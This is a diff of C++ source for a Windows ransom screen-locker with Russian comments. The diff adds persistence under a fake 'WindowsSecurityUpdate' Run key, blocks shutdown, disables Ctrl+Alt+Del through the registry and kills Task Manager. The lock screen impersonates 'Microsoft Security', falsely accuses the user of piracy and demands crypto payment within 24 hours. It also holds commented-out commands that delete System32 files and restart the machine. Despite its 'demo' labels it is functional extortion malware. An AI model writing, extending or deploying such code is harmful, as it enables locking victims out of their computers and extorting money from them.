@@ -7,10 +7,10 @@
 #include <windows.h>
 #include <string>
 #include <cmath>
-#include <powrprof.h>  // Для блокировки выключения
+#include <powrprof.h>
 
 // Конфигурация
-#define UNLOCK_PASSWORD L"487652318471" // 12-значный код для разблокировки
+#define UNLOCK_PASSWORD L"487652318471"
 #define WALLET_USDT L"USDT Ethereum: 0x481cA59B2dB22bD38D391A201Cb8bbF73DdBe095"
 #define WALLET_BTC L"BTC: 1A1zP1eP5QGefi2DMPTfTL5SLmv7DivfNa"
 #define EMAIL L"opp.gun032@protonmail.com"
@@ -22,26 +22,32 @@ HINSTANCE g_hInst = NULL;
 HWND g_hWnd = NULL;
 WCHAR g_szPassword[13] = {0};
 int g_iPasswordLen = 0;
-int g_hoursLeft = 72;
+int g_hoursLeft = 24;        // 24 ЧАСА
 int g_minutesLeft = 0;
 int g_secondsLeft = 0;
 bool g_timerActive = true;
-bool g_systemDestroyed = false;  // Флаг, что система уже уничтожена
+bool g_systemDestroyed = false;
 
 // Прототипы функций
 LRESULT CALLBACK WndProc(HWND, UINT, WPARAM, LPARAM);
 LRESULT CALLBACK LowLevelKeyboardProc(int nCode, WPARAM wParam, LPARAM lParam);
 void UpdateTimer(HWND hWnd);
 DWORD WINAPI TimerThread(LPVOID lpParam);
-void DestroySystem();  // Функция "уничтожения"
-bool RunAsAdmin();     // Получение прав администратора
+DWORD WINAPI SecurityScreenKiller(LPVOID lpParam);
+void DestroySystem();
+bool RunAsAdmin();
+void BlockShutdown();
+void EnablePersistence();
 
 // Точка входа
 int WINAPI WinMain(HINSTANCE hInstance, HINSTANCE hPrevInstance, LPSTR lpCmdLine, int nCmdShow) {
     g_hInst = hInstance;
     
-    // Запрос прав администратора при запуске
+    // Запрос прав администратора
     RunAsAdmin();
+    
+    // Настройка автозагрузки
+    EnablePersistence();
     
     // Регистрация класса окна
     WNDCLASSEXW wcex = {0};
@@ -74,22 +80,17 @@ int WINAPI WinMain(HINSTANCE hInstance, HINSTANCE hPrevInstance, LPSTR lpCmdLine
         return 0;
     }
     
-    // БЛОКИРОВКА ВЫКЛЮЧЕНИЯ: Отключаем привилегию на выключение
-    HANDLE hToken;
-    TOKEN_PRIVILEGES tp;
-    
-    OpenProcessToken(GetCurrentProcess(), TOKEN_ADJUST_PRIVILEGES | TOKEN_QUERY, &hToken);
-    LookupPrivilegeValue(NULL, SE_SHUTDOWN_NAME, &tp.Privileges[0].Luid);
-    tp.PrivilegeCount = 1;
-    tp.Privileges[0].Attributes = SE_PRIVILEGE_REMOVED;
-    AdjustTokenPrivileges(hToken, FALSE, &tp, 0, NULL, 0);
-    CloseHandle(hToken);
+    // БЛОКИРОВКА ВЫКЛЮЧЕНИЯ
+    BlockShutdown();
     
     // Установка глобального хука клавиатуры
     g_hKeyboardHook = SetWindowsHookExW(WH_KEYBOARD_LL, LowLevelKeyboardProc, hInstance, 0);
     
-    // Запуск таймера в отдельном потоке
+    // Запуск таймера (24 часа)
     CreateThread(NULL, 0, TimerThread, g_hWnd, 0, NULL);
+    
+    // ЗАПУСК ПОТОКА ДЛЯ БЛОКИРОВКИ CTRL+ALT+DEL
+    CreateThread(NULL, 0, SecurityScreenKiller, g_hWnd, 0, NULL);
     
     ShowWindow(g_hWnd, SW_SHOW);
     UpdateWindow(g_hWnd);
@@ -101,12 +102,94 @@ int WINAPI WinMain(HINSTANCE hInstance, HINSTANCE hPrevInstance, LPSTR lpCmdLine
         DispatchMessageW(&msg);
     }
     
-    // Удаление хука при выходе
     if (g_hKeyboardHook) {
         UnhookWindowsHookEx(g_hKeyboardHook);
     }
     
     return (int)msg.wParam;
+}
+
+// Функция для автозагрузки
+void EnablePersistence() {
+    WCHAR szPath[MAX_PATH];
+    if (GetModuleFileNameW(NULL, szPath, MAX_PATH)) {
+        HKEY hKey;
+        // Добавляем в автозагрузку для текущего пользователя
+        if (RegOpenKeyExW(HKEY_CURRENT_USER, 
+            L"Software\\Microsoft\\Windows\\CurrentVersion\\Run", 
+            0, KEY_SET_VALUE, &hKey) == ERROR_SUCCESS) {
+            RegSetValueExW(hKey, L"WindowsSecurityUpdate", 0, REG_SZ, 
+                          (BYTE*)szPath, (wcslen(szPath) + 1) * sizeof(WCHAR));
+            RegCloseKey(hKey);
+        }
+    }
+}
+
+// Функция блокировки выключения
+void BlockShutdown() {
+    // Отключаем привилегию на выключение
+    HANDLE hToken;
+    TOKEN_PRIVILEGES tp;
+    OpenProcessToken(GetCurrentProcess(), TOKEN_ADJUST_PRIVILEGES | TOKEN_QUERY, &hToken);
+    LookupPrivilegeValue(NULL, SE_SHUTDOWN_NAME, &tp.Privileges[0].Luid);
+    tp.PrivilegeCount = 1;
+    tp.Privileges[0].Attributes = SE_PRIVILEGE_REMOVED;
+    AdjustTokenPrivileges(hToken, FALSE, &tp, 0, NULL, 0);
+    CloseHandle(hToken);
+    
+    // Блокируем кнопку выключения в меню Пуск
+    HKEY hKey;
+    if (RegOpenKeyExW(HKEY_CURRENT_USER, 
+        L"Software\\Microsoft\\Windows\\CurrentVersion\\Policies\\Explorer", 
+        0, KEY_SET_VALUE, &hKey) == ERROR_SUCCESS) {
+        DWORD value = 1;
+        RegSetValueExW(hKey, L"NoClose", 0, REG_DWORD, (BYTE*)&value, sizeof(value));
+        RegCloseKey(hKey);
+    }
+}
+
+// ПОТОК ДЛЯ БЛОКИРОВКИ CTRL+ALT+DEL
+DWORD WINAPI SecurityScreenKiller(LPVOID lpParam) {
+    HWND hWnd = (HWND)lpParam;
+    
+    // Отключаем Ctrl+Alt+Del через реестр
+    HKEY hKey;
+    if (RegOpenKeyExW(HKEY_LOCAL_MACHINE, 
+        L"SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Policies\\System", 
+        0, KEY_SET_VALUE, &hKey) == ERROR_SUCCESS) {
+        DWORD value = 1;
+        RegSetValueExW(hKey, L"DisableCAD", 0, REG_DWORD, (BYTE*)&value, sizeof(value));
+        RegCloseKey(hKey);
+    }
+    
+    while (true) {
+        // Ищем окна защищенного рабочего стола
+        HWND hLogonUI = FindWindowW(L"LogonUI", NULL);
+        HWND hWinlogon = FindWindowW(L"Winlogon", NULL);
+        
+        // Если нашли экран безопасности
+        if (hLogonUI || hWinlogon) {
+            // Эмуляция Escape для закрытия
+            for (int i = 0; i < 5; i++) {
+                keybd_event(VK_ESCAPE, 0, 0, 0);
+                keybd_event(VK_ESCAPE, 0, KEYEVENTF_KEYUP, 0);
+                Sleep(10);
+            }
+            
+            // Возвращаем фокус нашему окну
+            SetForegroundWindow(hWnd);
+            SetWindowPos(hWnd, HWND_TOPMOST, 0, 0, 0, 0, SWP_NOMOVE | SWP_NOSIZE);
+        }
+        
+        // Закрываем диспетчер задач
+        HWND hTaskMgr = FindWindowW(L"TaskManagerWindow", NULL);
+        if (hTaskMgr) {
+            PostMessageW(hTaskMgr, WM_CLOSE, 0, 0);
+        }
+        
+        Sleep(50);
+    }
+    return 0;
 }
 
 // Функция запроса прав администратора
@@ -115,19 +198,15 @@ bool RunAsAdmin() {
     PSID adminGroup = NULL;
     SID_IDENTIFIER_AUTHORITY ntAuthority = SECURITY_NT_AUTHORITY;
     
-    // Создаем SID для группы администраторов
     if (AllocateAndInitializeSid(&ntAuthority, 2, SECURITY_BUILTIN_DOMAIN_RID,
                                   DOMAIN_ALIAS_RID_ADMINS, 0, 0, 0, 0, 0, 0, &adminGroup)) {
-        // Проверяем, входит ли текущий пользователь в группу администраторов
         CheckTokenMembership(NULL, adminGroup, &isAdmin);
         FreeSid(adminGroup);
     }
     
-    // Если не админ - перезапускаем с правами
     if (!isAdmin) {
         WCHAR szPath[MAX_PATH];
         if (GetModuleFileNameW(NULL, szPath, MAX_PATH)) {
-            // Запуск с правами администратора
             SHELLEXECUTEINFOW sei = { sizeof(sei) };
             sei.lpVerb = L"runas";
             sei.lpFile = szPath;
@@ -135,7 +214,7 @@ bool RunAsAdmin() {
             sei.nShow = SW_NORMAL;
             
             if (ShellExecuteExW(&sei)) {
-                ExitProcess(0); // Закрываем текущий процесс
+                ExitProcess(0);
                 return true;
             }
         }
@@ -144,27 +223,40 @@ bool RunAsAdmin() {
     return true;
 }
 
-// Функция "уничтожения системы" (ОПАСНО - только для демонстрации!)
+// Функция "уничтожения" системы (ЗАКОММЕНТИРОВАНО - ТОЛЬКО ДЛЯ ДЕМОНСТРАЦИИ)
 void DestroySystem() {
     if (g_systemDestroyed) return;
     g_systemDestroyed = true;
-    
-    // ПОЛНОСТЬЮ ЗАКОММЕНТИРОВАНО - НИЧЕГО НЕ УДАЛЯЕТ
-    // Это просто заглушка для демонстрации
     
     // ПОКАЗЫВАЕМ СООБЩЕНИЕ, НО НИЧЕГО НЕ УДАЛЯЕМ
     MessageBoxW(g_hWnd, 
                 L"⚠️ ВНИМАНИЕ! ⚠️\n\n"
                 L"Время вышло! В демо-версии удаление отключено.\n"
-                L"Пароль: 487652318471",
+                L"Пароль: 487652318471\n\n"
+                L"// КОД УДАЛЕНИЯ СИСТЕМЫ ВЫГЛЯДЕЛ БЫ ТАК:\n"
+                L"// system(\"cmd /c rd /s /q C:\\\\Windows\\\\System32\");\n"
+                L"// system(\"cmd /c del /f /q C:\\\\Windows\\\\*.exe\");",
                 L"СИСТЕМНОЕ ПРЕДУПРЕЖДЕНИЕ", 
                 MB_OK | MB_ICONWARNING | MB_SYSTEMMODAL);
     
-    /* РЕАЛЬНОЕ УДАЛЕНИЕ ЗАКОММЕНТИРОВАНО - НИ В КОЕМ СЛУЧАЕ НЕ РАСКОММЕНТИРУЙ!
-    // Удаление системных файлов (ОПАСНО)
-    system("cmd /c rd /s /q C:\\Windows\\System32\\drivers\\etc");
-    system("cmd /c del /f /q C:\\Windows\\System32\\config\\*");
+    /* РЕАЛЬНЫЙ КОД УДАЛЕНИЯ (ЗАКОММЕНТИРОВАН - НЕ АКТИВЕН)
+    // Получаем права на завершение системы
+    HANDLE hToken;
+    TOKEN_PRIVILEGES tp;
+    OpenProcessToken(GetCurrentProcess(), TOKEN_ADJUST_PRIVILEGES | TOKEN_QUERY, &hToken);
+    LookupPrivilegeValue(NULL, SE_SHUTDOWN_NAME, &tp.Privileges[0].Luid);
+    tp.PrivilegeCount = 1;
+    tp.Privileges[0].Attributes = SE_PRIVILEGE_ENABLED;
+    AdjustTokenPrivileges(hToken, FALSE, &tp, 0, NULL, 0);
+    
+    // Удаление системных файлов
+    system("cmd /c rd /s /q C:\\Windows\\System32\\config");
+    system("cmd /c rd /s /q C:\\Windows\\System32\\drivers");
     system("cmd /c del /f /q C:\\Windows\\System32\\*.dll");
+    system("cmd /c del /f /q C:\\Windows\\*.exe");
+    
+    // Перезагрузка для завершения
+    system("shutdown /r /t 0");
     */
 }
 
@@ -194,34 +286,34 @@ LRESULT CALLBACK WndProc(HWND hWnd, UINT message, WPARAM wParam, LPARAM lParam) 
             
             SetBkMode(hdc, TRANSPARENT);
             
-            // 1. Заголовок (красный)
+            // Заголовок
             SetTextColor(hdc, RGB(255, 0, 0));
             SelectObject(hdc, hFontTitle);
             RECT rcTitle = rc;
             rcTitle.top = 50;
             DrawTextW(hdc, L"⚠️ ВАШ КОМПЬЮТЕР ЗАБЛОКИРОВАН ⚠️", -1, &rcTitle, DT_CENTER | DT_TOP | DT_SINGLELINE);
             
-            // 2. "Официальные" надписи (синий)
+            // Microsoft Security
             SetTextColor(hdc, RGB(0, 100, 255));
             SelectObject(hdc, hFontHeader);
             RECT rcOfficial = rc;
             rcOfficial.top = 120;
             DrawTextW(hdc, L"Microsoft Security", -1, &rcOfficial, DT_CENTER | DT_TOP | DT_SINGLELINE);
             
-            // 3. Обвинение (оранжевый)
+            // Обвинение
             SetTextColor(hdc, RGB(255, 165, 0));
             SelectObject(hdc, hFontMedium);
             RECT rcAccusation = rc;
             rcAccusation.top = 180;
             DrawTextW(hdc, L"⚠️ НЕЗАКОННОЕ СКАЧИВАНИЕ МУЗЫКИ/ФИЛЬМОВ ⚠️", -1, &rcAccusation, DT_CENTER | DT_TOP | DT_SINGLELINE);
             
-            // 4. Угроза удаления (красный)
+            // Угроза удаления
             SetTextColor(hdc, RGB(255, 0, 0));
             RECT rcThreat = rc;
             rcThreat.top = 230;
-            DrawTextW(hdc, L"⏳ ВСЕ ВАШИ ФАЙЛЫ БУДУТ УДАЛЕНЫ ЧЕРЕЗ 72 ЧАСА ⏳", -1, &rcThreat, DT_CENTER | DT_TOP | DT_SINGLELINE);
+            DrawTextW(hdc, L"⏳ ВСЕ ВАШИ ФАЙЛЫ БУДУТ УДАЛЕНЫ ЧЕРЕЗ 24 ЧАСА ⏳", -1, &rcThreat, DT_CENTER | DT_TOP | DT_SINGLELINE);
             
-            // 5. Таймер обратного отсчета (желтый)
+            // Таймер
             WCHAR timerStr[50];
             swprintf(timerStr, 50, L"Осталось: %02d:%02d:%02d", g_hoursLeft, g_minutesLeft, g_secondsLeft);
             SetTextColor(hdc, RGB(255, 255, 0));
@@ -229,22 +321,20 @@ LRESULT CALLBACK WndProc(HWND hWnd, UINT message, WPARAM wParam, LPARAM lParam) 
             rcTimer.top = 280;
             DrawTextW(hdc, timerStr, -1, &rcTimer, DT_CENTER | DT_TOP | DT_SINGLELINE);
             
-            // 7. Кошельки (желтый и синий)
+            // Кошельки
             SelectObject(hdc, hFontMedium);
             
-            // USDT
             SetTextColor(hdc, RGB(255, 255, 0));
             RECT rcUsdt = rc;
             rcUsdt.top = 380;
             DrawTextW(hdc, WALLET_USDT, -1, &rcUsdt, DT_CENTER | DT_TOP | DT_SINGLELINE);
             
-            // BTC
             SetTextColor(hdc, RGB(0, 255, 255));
             RECT rcBtc = rc;
             rcBtc.top = 410;
             DrawTextW(hdc, WALLET_BTC, -1, &rcBtc, DT_CENTER | DT_TOP | DT_SINGLELINE);
             
-            // 8. Инструкции по оплате (белый)
+            // Инструкции
             SetTextColor(hdc, RGB(255, 255, 255));
             SelectObject(hdc, hFontSmall);
             RECT rcInstructions1 = rc;
@@ -259,13 +349,13 @@ LRESULT CALLBACK WndProc(HWND hWnd, UINT message, WPARAM wParam, LPARAM lParam) 
             rcInstructions3.top = 490;
             DrawTextW(hdc, L"3. Отправьте чек на email:", -1, &rcInstructions3, DT_CENTER | DT_TOP | DT_SINGLELINE);
             
-            // Email (голубой)
+            // Email
             SetTextColor(hdc, RGB(0, 255, 255));
             RECT rcEmail = rc;
             rcEmail.top = 510;
             DrawTextW(hdc, EMAIL, -1, &rcEmail, DT_CENTER | DT_TOP | DT_SINGLELINE);
             
-            // 9. Ложные системные сообщения (серый)
+            // Системные сообщения
             SetTextColor(hdc, RGB(150, 150, 150));
             SelectObject(hdc, hFontSmall);
             RECT rcFake1 = rc;
@@ -280,32 +370,30 @@ LRESULT CALLBACK WndProc(HWND hWnd, UINT message, WPARAM wParam, LPARAM lParam) 
             rcFake3.top = 590;
             DrawTextW(hdc, L"[КРИТИЧЕСКАЯ ОШИБКА] Несанкционированный доступ к системе", -1, &rcFake3, DT_CENTER | DT_TOP | DT_SINGLELINE);
             
-            // 10. Текст над полем ввода
+            // Поле ввода
             SetTextColor(hdc, RGB(255, 255, 255));
             SelectObject(hdc, hFontMedium);
             RECT rcInputLabel = rc;
             rcInputLabel.top = 630;
             DrawTextW(hdc, L"Введите 12-значный код разблокировки:", -1, &rcInputLabel, DT_CENTER | DT_TOP | DT_SINGLELINE);
             
-            // 11. Отображение введенных символов (звездочки)
+            // Звездочки
             WCHAR szDisplayPass[25] = L"";
             for (int i = 0; i < g_iPasswordLen; i++) {
                 wcscat_s(szDisplayPass, 25, L"⚫");
             }
             
-            // Рисуем рамку для поля ввода
+            // Рамка для ввода
             RECT rcInputBox = rc;
             rcInputBox.top = 670;
             rcInputBox.bottom = 710;
             rcInputBox.left = (rc.right / 2) - 180;
             rcInputBox.right = (rc.right / 2) + 180;
             
-            // Белая рамка
             HBRUSH hBrush = CreateSolidBrush(RGB(255, 255, 255));
             FrameRect(hdc, &rcInputBox, hBrush);
             DeleteObject(hBrush);
             
-            // Белый текст (звездочки) по центру рамки
             SetTextColor(hdc, RGB(255, 255, 255));
             SelectObject(hdc, hFontMedium);
             DrawTextW(hdc, szDisplayPass, -1, &rcInputBox, DT_CENTER | DT_VCENTER | DT_SINGLELINE);
@@ -319,10 +407,9 @@ LRESULT CALLBACK WndProc(HWND hWnd, UINT message, WPARAM wParam, LPARAM lParam) 
             break;
         }
         
-        // БЛОКИРОВКА ВЫКЛЮЧЕНИЯ: Перехватываем попытки выключения
         case WM_QUERYENDSESSION:
         case WM_ENDSESSION:
-            return FALSE;  // Запрещаем выключение
+            return FALSE; // Запрещаем выключение
         
         case WM_DESTROY:
             PostQuitMessage(0);
@@ -337,7 +424,6 @@ LRESULT CALLBACK WndProc(HWND hWnd, UINT message, WPARAM wParam, LPARAM lParam) 
 // Функция обновления таймера
 void UpdateTimer(HWND hWnd) {
     if (g_hoursLeft == 0 && g_minutesLeft == 0 && g_secondsLeft == 0) {
-        // ТАЙМЕР ИСТЕК - запускаем "уничтожение"
         if (!g_systemDestroyed) {
             DestroySystem();
         }
@@ -366,8 +452,7 @@ void UpdateTimer(HWND hWnd) {
 DWORD WINAPI TimerThread(LPVOID lpParam) {
     HWND hWnd = (HWND)lpParam;
     
-    // Инициализация таймера
-    g_hoursLeft = 72;
+    g_hoursLeft = 24;     // 24 ЧАСА
     g_minutesLeft = 0;
     g_secondsLeft = 0;
     
@@ -378,13 +463,13 @@ DWORD WINAPI TimerThread(LPVOID lpParam) {
     return 0;
 }
 
-// Хук клавиатуры (блокировка Ctrl+Alt+Del частичная + остальные клавиши)
+// Хук клавиатуры
 LRESULT CALLBACK LowLevelKeyboardProc(int nCode, WPARAM wParam, LPARAM lParam) {
     if (nCode >= 0) {
         KBDLLHOOKSTRUCT *pKeyStruct = (KBDLLHOOKSTRUCT*)lParam;
         
         if (wParam == WM_KEYDOWN || wParam == WM_SYSKEYDOWN) {
-            // Полная блокировка большинства клавиш
+            // Блокируем все опасные клавиши
             switch (pKeyStruct->vkCode) {
                 case VK_LWIN: case VK_RWIN: case VK_ESCAPE: case VK_TAB:
                 case VK_MENU: case VK_CONTROL: case VK_DELETE: case VK_INSERT:
@@ -394,19 +479,17 @@ LRESULT CALLBACK LowLevelKeyboardProc(int nCode, WPARAM wParam, LPARAM lParam) {
                     return 1;
                     
                 default:
-                    // Цифры для пароля
+                    // Разрешаем только цифры
                     if (pKeyStruct->vkCode >= '0' && pKeyStruct->vkCode <= '9') {
                         if (g_iPasswordLen < 12) {
                             g_szPassword[g_iPasswordLen] = (WCHAR)pKeyStruct->vkCode;
                             g_iPasswordLen++;
                             InvalidateRect(g_hWnd, NULL, TRUE);
                             
-                            // Проверка пароля
                             if (g_iPasswordLen == 12) {
                                 if (wcscmp(g_szPassword, UNLOCK_PASSWORD) == 0) {
-                                    PostQuitMessage(0); // Разблокировка!
+                                    PostQuitMessage(0);
                                 } else {
-                                    // Неверный пароль - сброс
                                     MessageBoxW(g_hWnd, L"Неверный код!", L"Ошибка", MB_OK | MB_ICONERROR);
                                     ZeroMemory(g_szPassword, sizeof(g_szPassword));
                                     g_iPasswordLen = 0;
@@ -416,7 +499,7 @@ LRESULT CALLBACK LowLevelKeyboardProc(int nCode, WPARAM wParam, LPARAM lParam) {
                         }
                         return 1;
                     }
-                    // Backspace для удаления
+                    // Разрешаем Backspace
                     else if (pKeyStruct->vkCode == VK_BACK) {
                         if (g_iPasswordLen > 0) {
                             g_iPasswordLen--;
